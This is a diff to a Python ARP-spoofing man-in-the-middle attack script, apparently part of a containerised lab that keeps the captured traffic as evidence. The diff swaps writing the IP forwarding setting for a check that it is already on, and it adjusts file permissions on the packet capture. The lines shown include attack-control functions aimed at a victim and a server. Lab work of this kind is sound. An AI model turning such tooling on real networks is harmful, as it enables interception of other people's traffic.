@@ -85,16 +85,25 @@ def send_restore_burst(victim_ip, victim_mac, server_ip, server_mac, iface="eth0
         time.sleep(0.1)
 
 
-def enable_ip_forwarding():
+def verify_ip_forwarding():
     try:
-        with open("/proc/sys/net/ipv4/ip_forward", "w", encoding="utf-8") as f:
-            f.write("1\n")
-    except Exception:
-        pass
+        with open("/proc/sys/net/ipv4/ip_forward", "r", encoding="utf-8") as f:
+            val = f.read().strip()
+    except OSError as exc:
+        print(f"[ERROR] Gagal membaca status ip_forward: {exc}", file=sys.stderr)
+        sys.exit(1)
+    if val != "1":
+        print(
+            f"[ERROR] IP forwarding tidak aktif (net.ipv4.ip_forward={val}). "
+            "Pastikan sysctls net.ipv4.ip_forward: '1' aktif pada service attacker di compose.yaml.",
+            file=sys.stderr,
+        )
+        sys.exit(1)
 
 
 def start_attack(victim_ip, victim_mac, server_ip, server_mac, iface="eth0", pcap_file="/evidence/mitm.pcap", interval=1.0):
-    enable_ip_forwarding()
+    os.umask(0o022)
+    verify_ip_forwarding()
     attacker_mac = get_mac(iface)
     os.makedirs(os.path.dirname(os.path.abspath(pcap_file)), exist_ok=True)
 
@@ -190,6 +199,13 @@ def stop_attack():
             pass
     # Kill any leftover tcpdump
     subprocess.run(["pkill", "-f", "tcpdump"], capture_output=True, check=False)
+
+    pcap_file = info.get("pcap_file")
+    if pcap_file and os.path.exists(pcap_file):
+        try:
+            os.chmod(pcap_file, 0o644)
+        except OSError:
+            pass
 
     # Stop poison loop process if separate
     if os.path.exists(PID_POISON_FILE):
